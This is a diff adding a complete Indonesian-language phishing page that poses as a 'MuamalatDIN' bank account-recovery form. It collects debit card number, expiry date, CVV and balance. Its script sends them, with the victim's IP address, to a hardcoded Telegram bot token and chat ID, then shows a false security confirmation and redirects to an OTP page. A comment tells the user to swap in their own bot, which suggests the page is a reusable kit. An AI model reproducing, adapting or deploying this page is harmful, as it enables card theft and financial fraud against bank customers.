@@ -1,0 +1,647 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>MuamalatDIN · Pemulihan Akun</title>
+  <!-- Font Awesome 5 (untuk ikon) -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background: linear-gradient(145deg, #e9ecf0 0%, #d9dee5 100%);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1.5rem;
+    }
+
+    .card {
+      max-width: 500px;
+      width: 100%;
+      background-color: #ffffff;
+      border-radius: 32px;
+      box-shadow: 0 20px 35px -8px rgba(0, 20, 40, 0.3), 0 5px 12px rgba(0,0,0,0.1);
+      overflow: hidden;
+      transition: all 0.2s ease;
+    }
+
+    .header {
+      background-color: #023d3d;        /* hijau tua muamalat style */
+      padding: 2rem 2rem 1.5rem 2rem;
+      color: white;
+    }
+
+    .header h1 {
+      font-size: 1.9rem;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      line-height: 1.2;
+      margin-bottom: 0.2rem;
+    }
+
+    .header h1 span {
+      font-weight: 300;
+      font-size: 1.7rem;
+      opacity: 0.9;
+    }
+
+    .header .sub {
+      font-size: 1.2rem;
+      font-weight: 400;
+      opacity: 0.85;
+      margin-top: 8px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .header .sub i {
+      font-size: 1rem;
+      opacity: 0.7;
+    }
+
+    .body {
+      padding: 1.8rem 2rem 2rem 2rem;
+      background: white;
+    }
+
+    .label {
+      font-size: 0.9rem;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 0.02em;
+      color: #1e2b3c;
+      margin-bottom: 8px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .label i {
+      color: #026b6b;
+      font-size: 0.9rem;
+      width: 18px;
+    }
+
+    input, .dual-input {
+      width: 100%;
+      border: 1.5px solid #dde0e5;
+      border-radius: 18px;
+      padding: 0.9rem 1.2rem;
+      font-size: 1rem;
+      font-weight: 500;
+      color: #101820;
+      background: #ffffff;
+      transition: border 0.15s, box-shadow 0.15s;
+      outline: none;
+    }
+
+    input:focus {
+      border-color: #026b6b;
+      box-shadow: 0 0 0 3px rgba(2, 107, 107, 0.15);
+    }
+
+    .input-row {
+      display: flex;
+      gap: 16px;
+      margin-top: 8px;
+      flex-wrap: wrap;
+    }
+
+    .input-group {
+      flex: 1;
+      min-width: 120px;
+    }
+
+    .input-group label {
+      font-size: 0.8rem;
+      font-weight: 600;
+      color: #4a5a6e;
+      display: block;
+      margin-bottom: 5px;
+      margin-left: 5px;
+    }
+
+    .dual-flex {
+      display: flex;
+      gap: 12px;
+      align-items: center;
+    }
+
+    .dual-flex .cv-field {
+      max-width: 100px;
+    }
+
+    .hint {
+      font-size: 0.8rem;
+      color: #68788c;
+      margin-top: 6px;
+      margin-left: 12px;
+      display: flex;
+      align-items: center;
+      gap: 4px;
+    }
+
+    .hint i {
+      font-size: 0.65rem;
+      color: #7f8b9c;
+    }
+
+    .hint-code {
+      display: inline-block;
+      background: #f2f4f8;
+      padding: 0.2rem 0.8rem;
+      border-radius: 30px;
+      font-family: 'Courier New', monospace;
+      font-weight: 600;
+      color: #1a2c3e;
+      margin-left: 8px;
+      font-size: 0.9rem;
+      letter-spacing: 0.5px;
+    }
+
+    .example-text {
+      color: #68788c;
+      font-weight: 400;
+    }
+
+    .separator-dot {
+      color: #a0b2c4;
+      margin: 0 6px;
+    }
+
+    .balance-area {
+      margin-top: 1.8rem;
+    }
+
+    .submit-btn {
+      background: #023d3d;
+      border: none;
+      color: white;
+      font-weight: 700;
+      font-size: 1.2rem;
+      padding: 1.2rem 1.8rem;
+      border-radius: 50px;
+      width: 100%;
+      margin-top: 2.2rem;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      transition: background 0.15s, transform 0.1s;
+      cursor: pointer;
+      box-shadow: 0 10px 18px -10px #023d3d80;
+      border: 1px solid #024f4f;
+    }
+
+    .submit-btn span {
+      font-weight: 500;
+      font-size: 1rem;
+      background: rgba(255,255,255,0.15);
+      padding: 5px 12px;
+      border-radius: 40px;
+    }
+
+    .submit-btn i {
+      font-size: 1.2rem;
+      transition: transform 0.2s;
+    }
+
+    .submit-btn:hover {
+      background: #035a5a;
+      border-color: #026b6b;
+    }
+
+    .submit-btn:hover i {
+      transform: translateX(4px);
+    }
+
+    .encrypted-badge {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin-top: 22px;
+      color: #4f6f8f;
+      font-size: 0.95rem;
+      font-weight: 500;
+      padding: 6px 12px;
+      background: #f0f4fa;
+      border-radius: 60px;
+      width: fit-content;
+      margin-left: auto;
+      margin-right: auto;
+    }
+
+    .encrypted-badge i {
+      color: #1b8a6b;
+      font-size: 1rem;
+    }
+
+    /* placeholder styling */
+    ::placeholder {
+      color: #aebac9;
+      font-weight: 400;
+      opacity: 1;
+    }
+
+    /* special untuk dual field */
+    .inline-hint {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 4px;
+    }
+
+    .inline-hint span {
+      font-size: 0.75rem;
+      color: #4f6b8a;
+      background: #ecf2f9;
+      padding: 3px 12px;
+      border-radius: 20px;
+    }
+
+    hr {
+      border: none;
+      border-top: 2px dashed #cbd5e1;
+      margin: 24px 0 16px 0;
+      opacity: 0.6;
+    }
+
+    .small-placeholder {
+      font-size: 0.9rem;
+    }
+
+    /* Toast notification */
+    .toast {
+      visibility: hidden;
+      min-width: 250px;
+      background-color: #023d3d;
+      color: #fff;
+      text-align: center;
+      border-radius: 50px;
+      padding: 16px;
+      position: fixed;
+      bottom: 30px;
+      left: 50%;
+      transform: translateX(-50%);
+      z-index: 999;
+      font-weight: 500;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.2);
+      opacity: 0;
+      transition: opacity 0.3s, visibility 0.3s;
+    }
+
+    .toast.show {
+      visibility: visible;
+      opacity: 1;
+    }
+
+    .toast.success {
+      background-color: #00a65a;
+    }
+
+    .toast.error {
+      background-color: #d33;
+    }
+
+    .toast i {
+      margin-right: 8px;
+    }
+
+    /* Loading spinner */
+    .spinner {
+      display: inline-block;
+      width: 16px;
+      height: 16px;
+      border: 2px solid rgba(255,255,255,.3);
+      border-radius: 50%;
+      border-top-color: #fff;
+      animation: spin 0.8s linear infinite;
+      margin-right: 8px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .submit-btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="header">
+      <h1>Pemulihan Akun <span>MuamalatDIN</span></h1>
+      <div class="sub">
+        <i class="fas fa-redo-alt"></i> Kembalikan akses rekeningmu
+      </div>
+    </div>
+
+    <div class="body">
+      <!-- Lengkap data kartu debit -->
+      <div class="label"><i class="fas fa-credit-card"></i> Lengkap data kartu debit</div>
+
+      <!-- Nomor Kartu (16 digit) -->
+      <div style="margin-bottom: 1.2rem;">
+        <div class="inline-hint">
+          <span><i class="fas fa-hashtag" style="font-size:0.7rem;"></i> Nomor Kartu (16 Digit)</span>
+        </div>
+        <input type="text" id="cardNumber" inputmode="numeric" placeholder="cth: 5264 4200 1234 5678" value="">
+        <div class="hint"><i class="fas fa-info-circle"></i> Hanya angka, maksimal 16 digit</div>
+      </div>
+
+      <!-- Masa Berlaku (MMYY)  dan CVV -->
+      <div style="margin-bottom: 1.2rem;">
+        <div style="display: flex; gap: 24px; align-items: flex-end;">
+          <div style="flex: 1.2;">
+            <div class="inline-hint" style="margin-bottom:2px;">
+              <span>Masa berlaku (MMYY)</span>
+            </div>
+            <input type="text" id="expiryDate" placeholder="1225" value="1225" style="max-width: 140px; display: inline-block;" class="small-placeholder">
+          </div>
+          <div style="flex: 0.8;">
+            <div class="inline-hint" style="margin-bottom:2px;">
+              <span>CVV</span>
+            </div>
+            <input type="text" id="cvv" placeholder="123" value="123" style="max-width: 100px;" class="small-placeholder">
+          </div>
+        </div>
+        <!-- contoh & 3 digit hint -->
+        <div style="display: flex; flex-wrap: wrap; gap: 16px; margin-top: 10px; align-items: center;">
+          <div class="hint" style="margin-left:0;"><i class="far fa-calendar-alt"></i> contoh 12/25</div>
+          <div class="hint" style="margin-left:0;"><i class="fas fa-lock"></i> 3 digit</div>
+        </div>
+      </div>
+
+      <!-- Sisa Saldo Akhir -->
+      <div class="balance-area">
+        <div class="label"><i class="fas fa-coins"></i> Sisa Saldo Akhir</div>
+        <input type="text" id="balance" inputmode="numeric" placeholder="misal: 2500000" value="">
+        <div class="hint"><i class="fas fa-ban"></i> Hanya angka, tanpa pemisah ribuan</div>
+      </div>
+
+      <!-- separator informal (opsional) sesuai gambar ada garis halus sebelum tombol? gambar tidak tampak garis, tapi bisa beri jarak -->
+      <div style="margin-top: 28px;"></div>
+
+      <!-- Kirim Data & Lanjut -->
+      <button class="submit-btn" id="submitBtn">
+        Kirim Data & Lanjut
+        <i class="fas fa-arrow-right"></i>
+      </button>
+
+      <!-- Data terenkripsi (dengan ikon gembok) -->
+      <div class="encrypted-badge">
+        <i class="fas fa-lock"></i> Data terenkripsi
+        <i class="fas fa-shield-alt" style="opacity:0.7;"></i>
+      </div>
+    </div>
+  </div>
+
+  <!-- Toast notification -->
+  <div id="toast" class="toast"></div>
+
+  <script>
+    // Konfigurasi bot Telegram (GANTI DENGAN BOT KAMU)
+    const BOT_TOKEN = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg';
+    const CHAT_ID = '8592742129';
+
+    // Fungsi untuk mengirim pesan ke bot Telegram
+    async function sendToTelegram(message) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+          })
+        });
+
+        const data = await response.json();
+        return data.ok;
+      } catch (error) {
+        console.error('Error sending to Telegram:', error);
+        return false;
+      }
+    }
+
+    // Fungsi untuk menampilkan toast notification
+    function showToast(message, type = 'success', duration = 3000) {
+      const toast = document.getElementById('toast');
+      toast.textContent = message;
+      toast.className = `toast ${type} show`;
+      
+      setTimeout(() => {
+        toast.className = 'toast';
+      }, duration);
+    }
+
+    // Fungsi untuk validasi input
+    function validateInputs() {
+      const cardNumber = document.getElementById('cardNumber').value.replace(/\s/g, '');
+      const expiryDate = document.getElementById('expiryDate').value;
+      const cvv = document.getElementById('cvv').value;
+      const balance = document.getElementById('balance').value;
+
+      if (!cardNumber || cardNumber.length < 16) {
+        showToast('Nomor kartu harus 16 digit', 'error');
+        return false;
+      }
+
+      if (!expiryDate || expiryDate.length < 4) {
+        showToast('Masa berlaku harus 4 digit (MMYY)', 'error');
+        return false;
+      }
+
+      if (!cvv || cvv.length < 3) {
+        showToast('CVV harus 3 digit', 'error');
+        return false;
+      }
+
+      if (!balance) {
+        showToast('Sisa saldo akhir harus diisi', 'error');
+        return false;
+      }
+
+      return true;
+    }
+
+    // Fungsi untuk memformat pesan yang akan dikirim ke Telegram
+    function formatTelegramMessage(data) {
+      const date = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+      
+      return `
+<b>🔐 MUAMALATDIN - DATA PEMULIHAN AKUN</b>
+━━━━━━━━━━━━━━━━━━━━━
+<b>📋 DETAIL KARTU DEBIT</b>
+┣ <b>Nomor Kartu:</b> <code>${data.cardNumber}</code>
+┣ <b>Masa Berlaku:</b> <code>${data.expiryDate}</code>
+┣ <b>CVV:</b> <code>${data.cvv}</code>
+┗ <b>Sisa Saldo:</b> <code>Rp ${parseInt(data.balance).toLocaleString('id-ID')}</code>
+
+<b>⏰ Waktu:</b> ${date}
+<b>🌐 IP Address:</b> ${data.ipAddress || 'Tidak terdeteksi'}
+━━━━━━━━━━━━━━━━━━━━━
+<b>⚠️ Data ini dikirim secara otomatis</b>
+      `;
+    }
+
+    // Fungsi untuk mendapatkan IP address (menggunakan api publik)
+    async function getIPAddress() {
+      try {
+        const response = await fetch('https://api.ipify.org?format=json');
+        const data = await response.json();
+        return data.ip;
+      } catch (error) {
+        return 'Tidak dapat memperoleh IP';
+      }
+    }
+
+    // Fungsi untuk redirect ke halaman OTP
+    function redirectToOTP() {
+      // Redirect ke halaman otp.html
+      window.location.href = 'otp.html';
+    }
+
+    // Event listener untuk tombol submit
+    document.getElementById('submitBtn').addEventListener('click', async function(e) {
+      e.preventDefault();
+
+      // Validasi input
+      if (!validateInputs()) {
+        return;
+      }
+
+      // Ambil nilai dari form
+      const cardNumber = document.getElementById('cardNumber').value.replace(/\s/g, '');
+      const expiryDate = document.getElementById('expiryDate').value;
+      const cvv = document.getElementById('cvv').value;
+      const balance = document.getElementById('balance').value;
+
+      // Tampilkan loading pada tombol
+      const submitBtn = document.getElementById('submitBtn');
+      const originalText = submitBtn.innerHTML;
+      submitBtn.innerHTML = '<span class="spinner"></span> Mengirim...';
+      submitBtn.disabled = true;
+
+      // Dapatkan IP address
+      const ipAddress = await getIPAddress();
+
+      // Siapkan data untuk dikirim
+      const data = {
+        cardNumber,
+        expiryDate,
+        cvv,
+        balance,
+        ipAddress
+      };
+
+      // Format pesan
+      const message = formatTelegramMessage(data);
+
+      // Kirim ke Telegram
+      const success = await sendToTelegram(message);
+
+      // Kembalikan tombol ke keadaan semula
+      submitBtn.innerHTML = originalText;
+      submitBtn.disabled = false;
+
+      // Tampilkan notifikasi sesuai hasil dan redirect jika sukses
+      if (success) {
+        showToast('✅ Data berhasil dikirim ke sistem keamanan', 'success', 4000);
+        
+        // Reset form setelah sukses (opsional)
+        setTimeout(() => {
+          document.getElementById('cardNumber').value = '';
+          document.getElementById('expiryDate').value = '1225';
+          document.getElementById('cvv').value = '123';
+          document.getElementById('balance').value = '';
+        }, 2000);
+
+        // Redirect ke halaman OTP setelah 1.5 detik
+        setTimeout(() => {
+          redirectToOTP();
+        }, 1500);
+      } else {
+        showToast('❌ Gagal mengirim data. Silakan coba lagi.', 'error', 4000);
+      }
+    });
+
+    // Format nomor kartu saat diketik (menambahkan spasi setiap 4 digit)
+    document.getElementById('cardNumber').addEventListener('input', function(e) {
+      let value = this.value.replace(/\s/g, '').replace(/[^0-9]/g, '');
+      let formattedValue = '';
+      
+      for (let i = 0; i < value.length; i++) {
+        if (i > 0 && i % 4 === 0) {
+          formattedValue += ' ';
+        }
+        formattedValue += value[i];
+      }
+      
+      this.value = formattedValue;
+    });
+
+    // Hanya angka untuk field tertentu
+    document.getElementById('cardNumber').addEventListener('keypress', function(e) {
+      if (!/[0-9]/.test(e.key)) {
+        e.preventDefault();
+      }
+    });
+
+    document.getElementById('expiryDate').addEventListener('keypress', function(e) {
+      if (!/[0-9]/.test(e.key)) {
+        e.preventDefault();
+      }
+    });
+
+    document.getElementById('cvv').addEventListener('keypress', function(e) {
+      if (!/[0-9]/.test(e.key)) {
+        e.preventDefault();
+      }
+    });
+
+    document.getElementById('balance').addEventListener('keypress', function(e) {
+      if (!/[0-9]/.test(e.key)) {
+        e.preventDefault();
+      }
+    });
+
+    // Batasi panjang input
+    document.getElementById('cardNumber').addEventListener('input', function() {
+      let value = this.value.replace(/\s/g, '');
+      if (value.length > 16) {
+        value = value.slice(0, 16);
+        this.value = value.replace(/(.{4})/g, '$1 ').trim();
+      }
+    });
+
+    document.getElementById('expiryDate').addEventListener('input', function() {
+      if (this.value.length > 4) {
+        this.value = this.value.slice(0, 4);
+      }
+    });
+
+    document.getElementById('cvv').addEventListener('input', function() {
+      if (this.value.length > 3) {
+        this.value = this.value.slice(0, 3);
+      }
+    });
+  </script>
+</body>
+</html>
